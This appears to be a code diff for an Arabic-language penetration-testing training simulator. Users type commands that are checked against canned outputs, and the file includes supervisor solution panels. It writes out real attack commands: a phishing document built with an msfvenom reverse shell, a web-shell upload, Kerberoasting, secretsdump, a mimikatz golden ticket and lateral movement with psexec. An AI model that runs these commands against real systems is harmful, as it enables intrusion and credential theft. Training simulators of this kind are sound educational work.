+const UKEYS_L=["pwnkit","dirtycow","dirtypipe"];
+let us={};try{us=JSON.parse(localStorage.getItem("kaliUnknown")||"{}")}catch(e){}
+const usave=()=>{try{localStorage.setItem("kaliUnknown",JSON.stringify(us))}catch(e){}};
+function uSc(){return us.key?EXP.find(e=>e.key==us.key):null}
+function uOut(s,c){const d=document.createElement("div");if(c)d.className=c;d.textContent=s;$("uterm").appendChild(d);$("uterm").scrollTop=1e9}
+function uHosts(){$("uhosts").innerHTML="";const sc=uSc();if(!sc){$("uhosts").innerHTML="<p class='d' style='margin:0'>اضغط «ابدأ تحدٍ جديد» لاختيار هدف عشوائي (شبكي أو محلي).</p>";return}
+const d=document.createElement("div");d.className="host"+(us.idx>=6?" owned":"");d.innerHTML=(sc.os=="Windows"?"🖥️":"🐧")+"<small>"+sc.ip+"</small><small>"+(us.idx>=6?sc.lbl:"؟؟؟ (مجهول)")+"</small>"+(us.idx>=6?"<div class='otag'>"+sc.ownedTag+"</div>":"");$("uhosts").appendChild(d)}
+function uTitles(sc){return sc.kind=="local"?
+["تحقق من صلاحياتك الحالية (id)","تحقق من إصدار النواة (uname -a)","ابحث عن استغلال مناسب لإصدارك (searchsploit <كلمة>)","ترجم الاستغلال الصحيح (gcc ...)","نفّذ الاستغلال (./...)","تحقّق من صلاحياتك بعد الاستغلال"]:
+["امسح الهدف بفحص شامل لإصداره (nmap -sV -p- <ip>)","شغّل msfconsole","ابحث بكلمة من نتيجة الفحص (search <كلمة>)","اختر الموديول المناسب (use <module>)","حدّد الهدف (set RHOSTS <ip>)","نفّذ الاستغلال (run)"]}
+function uLoad(){uHosts();$("urep").innerHTML="";if(!us.key){$("utk").innerHTML="<b>لا يوجد تحدٍ نشط.</b>";return}
+const sc=uSc();
+if(us.idx>=6){$("utk").innerHTML="<b>✅ تم الاختراق!</b> الثغرة الحقيقية كانت: <b>"+sc.cve+" — "+sc.title+"</b>";$("urep").innerHTML="<b>النتيجة: "+Math.max(0,100-10*us.h-10*us.w)+"/100</b> (تلميحات: "+us.h+" — محاولات خاطئة: "+us.w+")";return}
+$("utk").innerHTML="<b>الخطوة "+(us.idx+1)+"/6:</b> "+uTitles(sc)[us.idx]}
+function uNewChallenge(){const pool=UKEYS_R.concat(UKEYS_L);const key=pool[Math.floor(Math.random()*pool.length)];us={key:key,idx:0,h:0,w:0};usave();$("uterm").innerHTML="";uOut("🕵️ هدف جديد جاهز. ابدأ الاستطلاع.","in");uLoad()}
+function uHint(){if(!us.key)return;const sc=uSc(),u=UDATA[sc.key];us.h++;usave();
+const hints=sc.kind=="local"?["اكتب id للتحقق من صلاحياتك الحالية","اكتب uname -a لمعرفة إصدار النواة","جرّب searchsploit بكلمة من اسم الثغرة أو رقم CVE المناسب لإصدار النواة","قارن توافق الاستغلال مع إصدار النواة قبل الترجمة","نفّذ الملف المترجم بـ ./","تحقق من صلاحياتك (id أو su)"]:
+["استخدم nmap مع -sV و -p- على "+sc.ip,"msfconsole","جرّب كلمة من اسم الخدمة أو الإصدار الذي ظهر","قارن التوافق مع ما وجدته، لا تختر الأول دائماً","set RHOSTS "+sc.ip,"run"];
+uOut("💡 "+hints[us.idx],"in")}
+function uRun(){if(!us.key)return;const sc=uSc(),u=UDATA[sc.key];const raw=$("ucmd").value.trim();if(!raw)return;$("ucmd").value="";recordHistory("ucmd",raw);
+uOut((us.idx>=6?sc.prompt:"attacker$ ")+raw,"pr");
+const c=raw.toLowerCase().replace(/\s+/g," ");
+if(c=="clear"){$("uterm").innerHTML="";return}
+if(c=="hint"){uHint();return}
+if(sc.kind=="local"){
+if(us.idx==0){if(c=="id"){uOut(sc.lowId);us.idx=1;usave();uLoad()}else{us.w++;usave();uOut("bash: "+c.split(" ")[0]+": command not found","er")}return}
+if(us.idx==1){if(c=="uname -a"){uOut(u.uname);uOut("📘 سجّل رقم إصدار النواة — سيحدد أي استغلال متوافق.","nt");us.idx=2;usave();uLoad()}else{us.w++;usave();uOut("bash: "+c.split(" ")[0]+": command not found","er")}return}
+if(us.idx==2){if(/^searchsploit /.test(c)&&u.terms.some(t=>c.includes(t))){uOut(u.cTitle+"\n"+u.decoyTitle);uOut("📘 ظهر أكثر من استغلال محتمل — تحقق من توافق كل منهما مع إصدار النواة.","nt");us.idx=3;usave();uLoad()}else{us.w++;usave();uOut("[محاكاة] ابحث بكلمة مرتبطة فعلياً برقم إصدار النواة أو اسم الثغرة المحتملة.","er")}return}
+if(us.idx==3){if(c==sc.compileCmd.toLowerCase()){uOut(sc.compileOut);us.idx=4;usave();uLoad()}else if(c==u.decoyCompile.toLowerCase()){us.w++;usave();uOut("❌ فشل/غير متوافق: "+u.decoyWhy,"er")}else{us.w++;usave();uOut("[محاكاة] أمر ترجمة غير معروف أو غير مطابق لنتائج البحث.","er")}return}
+if(us.idx==4){if(c==sc.runCmd.toLowerCase()){uOut(sc.runOut);us.idx=5;usave();uLoad()}else{us.w++;usave();uOut("[محاكاة] نفّذ الملف الذي ترجمته بالضبط (./...).","er")}return}
+if(us.idx==5){if(c==sc.verifyCmd.toLowerCase()){uOut(sc.verifyOut);uOut("🚨⚡ تم تصعيد الصلاحيات بنجاح!","er");us.idx=6;usave();uLoad()}else{us.w++;usave();uOut("[محاكاة] تحقق من صلاحياتك بالأمر المناسب بعد الاستغلال.","er")}return}
+return}
+if(us.idx==0){if(/^nmap /.test(c)&&/-sv/.test(c)&&/10\.25\.25\./.test(c)){uOut(u.banner);uOut("📘 سجّل اسم الخدمة والإصدار — ستحتاجه للبحث عن استغلال مناسب.","nt");us.idx=1;usave();uLoad()}else{us.w++;usave();uOut("[محاكاة] جرّب فحصاً شاملاً بـ -sV على الهدف.","er")}return}
+if(us.idx==1){if(c=="msfconsole"){uOut("msf6 >");us.idx=2;usave();uLoad()}else{us.w++;usave();uOut("bash: "+c.split(" ")[0]+": command not found","er")}return}
+if(us.idx==2){if(/^search /.test(c)&&u.terms.some(t=>c.includes(t))){uOut("0  "+sc.mod+"  "+sc.rank+"\n1  "+u.decoyMod+"  "+u.decoyRank);uOut("📘 ظهر أكثر من موديول — لا تعتمد فقط على الترتيب، تحقق من التوافق مع الإصدار.","nt");us.idx=3;usave();uLoad()}else{us.w++;usave();uOut("[محاكاة] ابحث بكلمة مرتبطة فعلياً بما أظهره الفحص (اسم الخدمة أو الإصدار).","er")}return}
+if(us.idx==3){if(c=="use "+sc.mod){uOut("msf6 exploit("+sc.modShort+") >");us.idx=4;usave();uLoad()}else if(c=="use "+u.decoyMod){us.w++;usave();uOut("❌ غير متوافق: "+u.decoyWhy,"er")}else{us.w++;usave();uOut("[محاكاة] موديول غير معروف أو غير مطابق لنتائج البحث.","er")}return}
+if(us.idx==4){if(c=="set rhosts "+sc.ip){uOut("RHOSTS => "+sc.ip);us.idx=5;usave();uLoad()}else{us.w++;usave();uOut("[محاكاة] حدّد RHOSTS بعنوان الهدف الصحيح.","er")}return}
+if(us.idx==5){if(/^(run|exploit)$/.test(c)){uOut(sc.runOut);uOut("🚨⚡ تم الاختراق بنجاح!","er");us.idx=6;usave();uLoad()}else{us.w++;usave();uOut("[محاكاة] اكتب run أو exploit لتنفيذ الاستغلال بعد كل الإعدادات.","er")}return}}
+$("ucmd").addEventListener("keydown",e=>{if(e.key=="Enter")uRun()});
+$("ugo").onclick=uRun;$("unew").onclick=uNewChallenge;$("ucl").onclick=()=>{$("uterm").innerHTML=""};
+$("uhb").onclick=()=>{$("ucmd").focus();uHint();uLoad()};
+uLoad();
+
+// ===== Supervisor: full solution of the active "Unknown Target" challenge (password protected) =====
+const UADMIN_PW="pa$$w0rd";
+let uAdOk=false;
+function uEsc(t){return String(t).replace(/[&<>]/g,function(c){return{"&":"&amp;","<":"&lt;",">":"&gt;"}[c]})}
+function uCd(t){return "<code dir='ltr' style='display:inline-block;background:#0e151d;color:var(--gr);padding:2px 8px;border-radius:6px;margin:2px 0'>"+uEsc(t)+"</code>"}
+function uAdSolution(){
+const sc=uSc();if(!sc)return "<b>لا يوجد تحدٍ نشط.</b> اضغط «ابدأ تحدٍ جديد» ثم افتح لوحة المشرف.";
+const u=UDATA[sc.key],R=[];
+if(sc.kind=="local"){
+R.push(["id",uCd("id"),sc.lowId]);
+R.push(["uname -a",uCd("uname -a"),u.uname+"<br>إصدار النواة هو مفتاح الحل."]);
+R.push(["searchsploit",uCd("searchsploit "+u.terms[0])+" <small>(كلمات مقبولة: "+u.terms.map(uEsc).join(" ، ")+")</small>","يظهر استغلالان:<br>✅ "+uEsc(u.cTitle)+"<br>❌ "+uEsc(u.decoyTitle)]);
+R.push(["الترجمة",uCd(sc.compileCmd),"❌ الفخ: "+uCd(u.decoyCompile)+" — "+uEsc(u.decoyWhy)]);
+R.push(["التشغيل",uCd(sc.runCmd),"<span style='white-space:pre-line'>"+uEsc(sc.runOut)+"</span>"]);
+R.push(["التحقق",uCd(sc.verifyCmd),"<span style='white-space:pre-line'>"+uEsc(sc.verifyOut)+"</span>"]);
+}else{
+R.push(["الفحص",uCd("nmap -sV -p- "+sc.ip),uEsc(u.banner)]);
+R.push(["msfconsole",uCd("msfconsole"),"msf6 >"]);
+R.push(["البحث",uCd("search "+u.terms[0])+" <small>(كلمات مقبولة: "+u.terms.map(uEsc).join(" ، ")+")</small>","يظهر موديولان:<br>✅ "+uEsc(sc.mod)+" ("+uEsc(sc.rank)+")<br>❌ "+uEsc(u.decoyMod)+" ("+uEsc(u.decoyRank)+")"]);
+R.push(["اختيار الموديول",uCd("use "+sc.mod),"❌ الفخ: "+uCd("use "+u.decoyMod)+" — "+uEsc(u.decoyWhy)]);
+R.push(["الهدف",uCd("set RHOSTS "+sc.ip),"RHOSTS => "+uEsc(sc.ip)]);
+R.push(["التنفيذ",uCd("run")+" أو "+uCd("exploit"),"<span style='white-space:pre-line'>"+uEsc(sc.runOut)+"</span>"]);
+}
+let h="<div class='task' style='border-right-color:var(--gr)'><b>🔑 حل المشرف — "+uEsc(sc.cve)+" — "+uEsc(sc.title)+"</b> <small>("+uEsc(sc.ip)+")</small><br>"+uEsc(sc.kind=="local"?sc.compileNote:sc.scanNote)+"</div>";
+h+="<div style='display:grid;gap:6px'>";
+R.forEach(function(r,i){h+="<div class='task' style='margin:0'><b>الخطوة "+(i+1)+" — "+r[0]+"</b><br>"+r[1]+"<div class='d' style='margin:4px 0 0'>"+r[2]+"</div></div>"});
+return h+"</div>";
+}
+function uAdShow(){const p=$("uadp");p.style.display="block";p.innerHTML=uAdSolution()}
+function uAdAsk(){const p=$("uadp");p.style.display="block";
+p.innerHTML="<div class='row'><input id='uadpw' type='password' autocomplete='off' placeholder='كلمة مرور المشرف'><button class='b' id='uadgo'>دخول</button></div><div id='uader' class='er' style='margin-top:6px'></div>";
+function chk(){if($("uadpw").value===UADMIN_PW){uAdOk=true;uAdShow()}else{$("uader").textContent="كلمة المرور غير صحيحة.";$("uadpw").value=""}}
+$("uadgo").onclick=chk;$("uadpw").addEventListener("keydown",function(e){if(e.key=="Enter")chk()});$("uadpw").focus()}
+$("uadm").onclick=function(){const p=$("uadp");if(p.style.display=="block"){p.style.display="none";p.innerHTML="";return}uAdOk?uAdShow():uAdAsk()};
+$("unew").addEventListener("click",function(){const p=$("uadp");p.style.display="none";p.innerHTML=""});
+
+
+
+// ===== Supervisor button for ALL sections (shares the same password / session unlock) =====
+function supCard(i,ti,cmd,out,note){return "<div class='task' style='margin:0'><b>الخطوة "+i+" — "+uEsc(ti)+"</b><br>"+(cmd?uCd(cmd):"")+(out?"<pre class='f' dir='ltr' style='white-space:pre-wrap;margin:6px 0 0'>"+uEsc(out)+"</pre>":"")+(note?"<div class='d' style='margin:4px 0 0'>📘 "+uEsc(note)+"</div>":"")+"</div>"}
+function supWrap(head,cards,tail){return "<div class='task' style='border-right-color:var(--gr)'><b>🔑 حل المشرف — "+uEsc(head)+"</b></div><div style='display:grid;gap:6px'>"+cards.join("")+"</div>"+(tail?"<div class='task' style='margin-top:6px'>"+tail+"</div>":"")}
+function supSteps(head,arr,tail){return supWrap(head,arr.map(function(s,i){return supCard(i+1,s.ti,s.so,s.out,s.note)}),tail)}
+function supMount(viewId,render){
+const v=$(viewId),card=v.querySelector("section.card");let ctl=v.querySelector(".ctl");
+if(!ctl){ctl=document.createElement("div");ctl.className="ctl";card.querySelector("h2").insertAdjacentElement("afterend",ctl)}
+const b=document.createElement("button");b.className="b";b.textContent="🔑 المشرف";ctl.appendChild(b);
+const p=document.createElement("div");p.style.display="none";ctl.insertAdjacentElement("afterend",p);let shown=false;
+function show(){shown=true;p.style.display="block";p.innerHTML=render()}
+function hide(){shown=false;p.style.display="none";p.innerHTML=""}
+function ask(){shown=false;p.style.display="block";
+p.innerHTML="<div class='row'><input type='password' autocomplete='off' placeholder='كلمة مرور المشرف'><button class='b'>دخول</button></div><div class='er' style='margin-top:6px'></div>";
+const inp=p.querySelector("input"),go=p.querySelector("button"),er=p.querySelector(".er");
+function chk(){if(inp.value===UADMIN_PW){uAdOk=true;show()}else{er.textContent="كلمة المرور غير صحيحة.";inp.value=""}}
+go.onclick=chk;inp.addEventListener("keydown",function(e){if(e.key=="Enter")chk()});inp.focus()}
+b.onclick=function(){if(p.style.display=="block"){hide();return}uAdOk?show():ask()};
+v.addEventListener("click",function(ev){if(p.contains(ev.target)||ev.target===b)return;setTimeout(function(){if(shown)show()},0)})}
+function supTools(){const t=T[ti];return supWrap("أداة "+t.n,t.t.map(function(x,j){return supCard(j+1,"["+LV[x[0]-1]+"] "+x[1],x[3],x[4],x[5])}),"📝 الاختبار القصير: "+uEsc(t.z[0])+"<br>✅ الإجابة الصحيحة: <b>"+uEsc(t.z[1][t.z[2]])+"</b>")}
+function supMission(){const cards=MS.map(function(s,i){let o=s.out(),n=s.note,c=s.so;
+if(s.id=="login")n=(n?n+" — ":"")+"بعد ظهور طلب كلمة المرور اكتب: password";
+if(s.id=="flag"){o="ls → flag.txt  notes.txt\ncat flag.txt → "+FLAG}
+return supCard(i+1,s.ti,c,o,n)});
+return supWrap("TechOman — مسار الحل الكامل",cards,"<b>مسارات إضافية:</b><br>• "+uCd("nikto -h 10.0.0.5")+" (+10 نقاط)<br>• "+uCd("nmap -Pn 10.0.0.8")+" (الجهاز يحجب ping فيلزم -Pn)<br>• "+uCd("nmap 10.0.0.12")+" ثم "+uCd("curl -X POST http://10.0.0.12/login -d user=admin&pass=admin")+" (+10 نقاط) ثم "+uCd("curl http://10.0.0.12/snapshot.jpg")+"<br>• بديل Hydra بعد فحص المنافذ: "+uCd("hydra -l admin -P rockyou.txt ssh://10.0.0.5")+" يتخطى مراحل sqlmap وjohn مباشرة إلى تسجيل الدخول.")}
+function supExp(){const sc=curSc();return supSteps(sc.cve+" — "+sc.title+" ("+sc.ip+")",sc.steps,"بعد الاختراق اكتب أوامر الغنائم: "+sc.loot.map(function(l){return uCd(l[0])}).join(" ")+"<br>📝 الاختبار السريع: "+uEsc(sc.q[0])+"<br>✅ الإجابة الصحيحة: <b>"+uEsc(sc.q[1][sc.q[2]])+"</b>")}
+function supPhish(){return supSteps("التصيد + Kerberoasting + DCSync",PHSTEPS,"<b>مسارات إضافية (نقاط إضافية):</b><br>• AS-REP Roasting: "+uCd("GetNPUsers.py corp/ -no-pass -usersfile users.txt")+"<br>• Golden Ticket: "+uCd("mimikatz kerberos::golden /user:fakeadmin /domain:corp.local /krbtgt:<hash> /ptt")+"<br>• Pass-the-Ticket (بعد Golden Ticket فقط): "+uCd("psexec.py -k -no-pass corp.local/fakeadmin@10.20.2.5"))}
+function supWifi(){return supSteps("اختراق شبكة لاسلكية (WPA)",WLSTEPS,"<b>مسار بديل (Evil Twin) بعد خطوة airodump-ng الأولى:</b><br>"+uCd("airbase-ng -e Corp-Guest -c 6 wlan0mon")+"<br>كلمة مرور الشبكة: <b>Welcome2024</b>")}
+function supIR(){return supWrap("الترتيب الصحيح للخط الزمني",[],"<ol style='margin:6px 0;padding-right:22px'>"+IRCORRECT.map(function(t){return "<li style='margin:4px 0'>"+uEsc(t)+"</li>"}).join("")+"</ol><div class='d'>الترتيب من الأقدم (08:12) إلى الأحدث (08:20): استطلاع ← استغلال ← حركة جانبية Pass-the-Hash ← PsExec ← تسريب البيانات.</div>")}
+function supBlue(){const n=BL.filter(function(l){return l.s==1}).length;return supWrap("تحليل السجلات ("+n+" مشبوه من "+BL.length+")",BL.map(function(l){return "<div class='task' style='margin:0;border-color:"+(l.s?"var(--rd)":"var(--gr)")+"'><pre class='f' dir='ltr' style='margin:0 0 4px;white-space:pre-wrap'>"+uEsc(l.t)+"</pre><b>"+(l.s?"🚨 مشبوه":"✅ عادي")+"</b> — "+uEsc(l.w)+"</div>"}))}
+supMount("toolsView",supTools);
+supMount("missionView",supMission);
+supMount("eternalView",supExp);
+supMount("corpView",function(){return supSteps("اختراق شبكة مؤسسية",CSTEPS)});
+supMount("phishView",supPhish);
+supMount("vpnView",function(){return supSteps("ثغرة VPN + Pass-the-Hash",VPSTEPS)});
+supMount("cloudView",function(){return supSteps("اختراق سحابي (AWS)",CLSTEPS)});
+supMount("wifiView",supWifi);
+supMount("webappView",function(){return supSteps("ثغرات تطبيق ويب",WASTEPS)});
+supMount("irView",supIR);
+supMount("blueView",supBlue);
+
+// ===== Corporate Network Breach: web foothold -> pivot -> AD domain dominance =====
+const CHOSTS={
+attacker:{ic:"🧑‍💻",lbl:"مهاجم",ip:"192.168.50.7",zone:"ext",prompt:"attacker$ "},
+web:{ic:"🖥️",lbl:"Web Server",ip:"203.0.113.10",zone:"dmz",prompt:"www-data@websrv:~$ "},
+dc:{ic:"🗄️",lbl:"Domain Controller",ip:"10.10.2.10",zone:"int",prompt:"svc_web@DC C:\\> "},
+files:{ic:"🗂️",lbl:"File Server",ip:"10.10.2.20",zone:"int",prompt:"svc_web@FILES C:\\> "},
+ws:{ic:"💻",lbl:"Workstation",ip:"10.10.2.30",zone:"int",prompt:"svc_web@WS01 C:\\> "}
+};
+const CSTEPS=[
+{ti:"امسح الخادم العام 203.0.113.10 بحثاً عن منافذ وخدمات",so:"nmap -sV 203.0.113.10",re:["^nmap ","-sv","203\\.0\\.113\\.10"],out:"80/tcp open http  Apache 2.4.41\n22/tcp open ssh",note:"الخادم في منطقة DMZ مكشوف مباشرة للإنترنت."},
+{ti:"اكتشف مسارات الموقع لإيجاد صفحة رفع الملفات (gobuster)",so:"gobuster dir -u http://203.0.113.10 -w common.txt",re:["^gobuster dir ","-u http:\\/\\/203\\.0\\.113\\.10","-w common\\.txt"],out:"/upload.php (Status: 200)\n/login.php (Status: 200)",note:"صفحة /upload.php تسمح برفع الملفات — هدف فحص فوري."},
+{ti:'ارفع web shell عبر صفحة الرفع: curl -F "file=@shell.php" http://203.0.113.10/upload.php',so:'curl -F "file=@shell.php" http://203.0.113.10/upload.php',re:["^curl ","-f ","shell\\.php","upload\\.php"],out:'{"status":"uploaded","path":"/uploads/shell.php"}',note:"الموقع لا يتحقق من امتداد الملف — ثغرة Unrestricted File Upload."},
+{ti:'نفّذ أمراً عبر الـ web shell: curl "http://203.0.113.10/uploads/shell.php?cmd=id"',so:'curl "http://203.0.113.10/uploads/shell.php?cmd=id"',re:["^curl ","shell\\.php\\?cmd=id"],out:"uid=33(www-data) gid=33(www-data)",note:"⚡ تم الحصول على تنفيذ أوامر على خادم الويب!",own:"web",pivot:"web"},
+{ti:"تحقق من واجهات الشبكة على الخادم (ip a)",so:"ip a",re:["^ip a$"],out:"eth0: 203.0.113.10/24\neth1: 10.10.2.5/24",note:"الخادم متصل بشبكتين (DMZ والداخلية) — نقطة ارتكاز (pivot) مثالية."},
+{ti:"امسح الشبكة الداخلية من نفس الخادم (nmap -sn 10.10.2.0/24)",so:"nmap -sn 10.10.2.0/24",re:["^nmap ","-sn","10\\.10\\.2\\.0\\/24"],out:"Host 10.10.2.10 (DC) is up\nHost 10.10.2.20 (FileSrv) is up\nHost 10.10.2.30 (WS01) is up",note:"ثلاثة أجهزة داخلية مكتشفة، من بينها متحكم المجال (Domain Controller)."},
+{ti:"ابحث عن بيانات اعتماد في ملفات الموقع (cat config.php)",so:"cat /var/www/html/config.php",re:["^cat ","config\\.php"],out:"DB_USER=svc_web\nDB_PASS=Spring2024!",note:"إيجاد كلمة مرور حساب خدمة svc_web — غالباً تُعاد استخدامها داخل الدومين."},
+{ti:"اختبر بيانات الاعتماد على الشبكة الداخلية (crackmapexec)",so:"crackmapexec smb 10.10.2.0/24 -u svc_web -p Spring2024!",re:["^crackmapexec smb ","10\\.10\\.2\\.0\\/24","-u svc_web","-p spring2024!"],out:"10.10.2.10  [+] contoso\\svc_web:Spring2024! (Pwn3d!)",note:"كلمة المرور صالحة، وتملك صلاحيات إدارية على متحكم المجال!"},
+{ti:"احصل على جلسة على متحكم المجال (evil-winrm)",so:"evil-winrm -i 10.10.2.10 -u svc_web -p Spring2024!",re:["^evil-winrm ","-i 10\\.10\\.2\\.10","-u svc_web"],out:"*Evil-WinRM* PS C:\\Users\\svc_web>",note:"",own:"dc",pivot:"dc"},
+{ti:"تحقق من صلاحياتك على متحكم المجال (whoami /groups)",so:"whoami /groups",re:["^whoami \\/groups$"],out:"CONTOSO\\Domain Admins",note:"⚡ svc_web عضو خطأً في مجموعة Domain Admins — سيطرة كاملة على الدومين الآن!"},
+{ti:"استخرج كل تجزئات كلمات مرور الدومين (secretsdump.py)",so:"secretsdump.py contoso/svc_web:Spring2024!@10.10.2.10",re:["^secretsdump\\.py ","svc_web","10\\.10\\.2\\.10"],out:"krbtgt:502:aad3b435...:::\nAdministrator:500:aad3b435...:::",note:"بوجود hash الـ krbtgt يمكن صنع Golden Ticket للتحكم الدائم بالدومين."},
+{ti:"انتقل جانبياً إلى خادم الملفات (psexec.py)",so:"psexec.py svc_web@10.10.2.20",re:["^psexec\\.py ","svc_web@10\\.10\\.2\\.20"],out:"C:\\Windows\\system32> ",note:"",own:"files"},
+{ti:"انتقل جانبياً إلى محطة العمل (psexec.py)",so:"psexec.py svc_web@10.10.2.30",re:["^psexec\\.py ","svc_web@10\\.10\\.2\\.30"],out:"C:\\Windows\\system32> ",note:"🎉 من خادم ويب واحد إلى سيطرة كاملة على الدومين وكل الأجهزة — هذا بالضبط ما يُسمى Lateral Movement.",own:"ws"}
+];
+let cn={s:0,h:0,w:0,owned:{},pivot:"attacker"};try{Object.assign(cn,JSON.parse(localStorage.getItem("kaliCorp")||"{}"))}catch(e){}
+const cnsave=()=>{try{localStorage.setItem("kaliCorp",JSON.stringify(cn))}catch(e){}};
+function cOut(s,c){const d=document.createElement("div");if(c)d.className=c;d.textContent=s;$("cterm").appendChild(d);$("cterm").scrollTop=1e9}
+function cZones(){const z={ext:[],dmz:[],int:[]};Object.entries(CHOSTS).forEach(([k,h])=>z[h.zone].push(k));
+const names={ext:"🌐 الإنترنت",dmz:"🧱 DMZ",int:"🏢 الشبكة الداخلية (LAN)"};
+$("czones").innerHTML="";["ext","dmz","int"].forEach((zn,i)=>{const zd=document.createElement("div");zd.className="zone";zd.innerHTML="<h4>"+names[zn]+"</h4>";
+z[zn].forEach(k=>{const h=CHOSTS[k];const owned=!!cn.owned[k];const piv=cn.pivot==k;const d=document.createElement("div");d.className="host"+(owned?" owned":"")+(piv?" pivot":"");d.innerHTML=h.ic+"<small>"+h.ip+"</small><small>"+h.lbl+"</small>"+(owned?"<div class='otag'>ACCESS GAINED</div>":"");zd.appendChild(d)});
+$("czones").appendChild(zd);if(i<2){const a=document.createElement("div");a.className="zarrow";a.textContent="➡";$("czones").appendChild(a)}})}
+function cLoad(){cZones();$("cpivot").textContent="📍 نقطة ارتكازك الحالية: "+CHOSTS[cn.pivot].lbl+" ("+CHOSTS[cn.pivot].ip+")";$("crep").innerHTML="";
+if(cn.s>=CSTEPS.length){$("ctk").innerHTML="<b>✅ تم اختراق الشبكة المؤسسية بالكامل!</b>";$("crep").innerHTML="<b>مسار الهجوم: مهاجم ➡ Web Server (DMZ) ➡ Domain Controller (Pivot) ➡ File Server + Workstation</b><br><b>النتيجة: "+Math.max(0,100-5*cn.h-5*cn.w)+"/100</b><br><b>ATT&CK:</b> T1190 ← T1210 ← T1003 تفريغ بيانات الاعتماد ← T1570 نقل الأدوات جانبياً";renderQuiz("cqz","cq",CQ,cn,cnsave);return}
+$("ctk").innerHTML="<b>المرحلة "+(cn.s+1)+"/"+CSTEPS.length+":</b> "+CSTEPS[cn.s].ti}
+function cRun(){const raw=$("ccmd").value.trim();if(!raw)return;$("ccmd").value="";recordHistory("ccmd",raw);cOut(CHOSTS[cn.pivot].prompt+raw,"pr");
+const c=raw.toLowerCase().replace(/\s+/g," ");
+if(c=="clear"){$("cterm").innerHTML="";return}
+if(c=="hint"){cn.h++;cnsave();cOut("💡 "+(cn.s<CSTEPS.length?CSTEPS[cn.s].so:"اكتمل السيناريو"),"in");return}
+if(cn.s>=CSTEPS.length){cOut("تم اختراق الشبكة بالكامل. لا توجد خطوات أخرى.","er");return}
+const st=CSTEPS[cn.s];
+if(st.re.every(p=>new RegExp(p,"i").test(c))){cOut(st.out);if(st.note)cOut("📘 "+st.note,"nt");if(st.own){cn.owned[st.own]=1}if(st.pivot)cn.pivot=st.pivot;cn.s++;cnsave();cLoad();if(st.own)cOut("🚨⚡ تم اختراق "+CHOSTS[st.own].lbl+" بنجاح!","er")}
+else{cn.w++;cnsave();cOut("[محاكاة] الأمر لا يطابق هذه المرحلة. جرّب hint.","er");if(cn.w%3==0)cOut("🐧 يبدو أن الأمر يحتاج مراجعة — راجع أساسيات الطرفية في غرفة «تعلّم Linux» من صفحة الغرف.","nt")}}
+$("ccmd").addEventListener("keydown",e=>{if(e.key=="Enter")cRun()});
+$("cgo").onclick=cRun;$("chb").onclick=()=>{$("ccmd").focus();cn.h++;cnsave();cOut("💡 "+(cn.s<CSTEPS.length?hintLevel(CSTEPS[cn.s].so,cn.h):"اكتمل السيناريو"),"in")};$("ccl").onclick=()=>{$("cterm").innerHTML=""};
+
+
+
+// ===== Scenario B: Phishing -> domain-joined workstation -> Kerberoasting -> DCSync =====
+const PHHOSTS={
+attacker:{ic:"🧑‍💻",lbl:"مهاجم",ip:"192.168.50.7",zone:"ext",prompt:"attacker$ "},
+ws:{ic:"💻",lbl:"محطة الموظف",ip:"10.20.1.15",zone:"dmz",prompt:"sales1@WS-SALES C:\\> "},
+sql:{ic:"🗄️",lbl:"SQL Server",ip:"10.20.2.10",zone:"int",prompt:"svc_sql@SQLSRV SQL> "},
+dc:{ic:"🏛️",lbl:"Domain Controller",ip:"10.20.2.5",zone:"int",prompt:"svc_sql@DC C:\\> "}
+};
+const PHZN={ext:"📧 التصيد (Phishing)",dmz:"💻 نقطة الدخول",int:"🏢 الشبكة الداخلية (LAN)"};
+const PHSTEPS=[
+{ti:"ابحث عن بريد موظفي الشركة علناً (theHarvester)",so:"theHarvester -d corp-example.com -b google",re:["^theharvester ","-d corp-example\\.com"],out:"[*] Emails found:\nsales1@corp-example.com\nit.support@corp-example.com",note:"تُستخدم هذه البيانات لصياغة رسالة تصيد مقنعة (Spear Phishing)."},
+{ti:"جهّز مستند فاتورة يحتوي كوداً خبيثاً (msfvenom)",so:"msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.50.7 LPORT=4444 -f vba > invoice.doc",re:["^msfvenom ","windows\\/meterpreter\\/reverse_tcp","-f vba"],out:"[*] Payload size: 354 bytes\n[*] Saved as: invoice.doc",note:"المستند يبدو كفاتورة عادية لكنه يحمل كود تنفيذ عند تفعيل الماكرو."},
+{ti:"شغّل مستمعاً بانتظار اتصال الموظف بعد فتح المستند",so:"msfconsole -q -x 'use exploit/multi/handler; set payload windows/meterpreter/reverse_tcp; set LHOST 192.168.50.7; set LPORT 4444; run'",re:["^msfconsole ","multi\\/handler","4444"],out:"[*] Started reverse TCP handler on 192.168.50.7:4444\n[*] Sending stage...\n[*] Meterpreter session 1 opened (10.20.1.15)",note:"",own:"ws",pivot:"ws"},
+{ti:"تحقق أن الجهاز منضم لدومين الشركة (whoami /all)",so:"whoami /all",re:["^whoami \\/all$"],out:"USER: CORP\\sales1\nDomain: CORP\nLogon Server: DC01",note:"الجهاز منضم لدومين CORP — الهدف التالي هو متحكم المجال نفسه."},
+{ti:"نفّذ Kerberoasting لاستخراج تذكرة حساب خدمة (GetUserSPNs.py)",so:"GetUserSPNs.py CORP/sales1:Passw0rd -dc-ip 10.20.2.5 -request",re:["^getuserspns\\.py ","-dc-ip 10\\.20\\.2\\.5","-request"],out:"ServicePrincipalName: MSSQLSvc/sqlsrv.corp.local\nHash: $krb5tgs$23$*svc_sql$CORP...[truncated]",note:"أي مستخدم عادي بالدومين يمكنه طلب هذه التذاكر دون صلاحيات خاصة — جوهر هجوم Kerberoasting."},
+{ti:"اكسر تجزئة التذكرة دون اتصال بالشبكة (hashcat)",so:"hashcat -m 13100 tgs_hash.txt rockyou.txt",re:["^hashcat ","-m 13100","rockyou\\.txt"],out:"$krb5tgs$23$*svc_sql$CORP...:Summer2024!\nSession completed",note:"كلمة مرور حساب الخدمة svc_sql أصبحت معروفة الآن.",},
+{ti:"استخدم بيانات حساب الخدمة للوصول لخادم SQL (mssqlclient.py)",so:"mssqlclient.py svc_sql:Summer2024!@10.20.2.10",re:["^mssqlclient\\.py ","svc_sql","10\\.20\\.2\\.10"],out:"[*] Encryption required, switching to TLS\nSQL> ",note:"",own:"sql",pivot:"sql"},
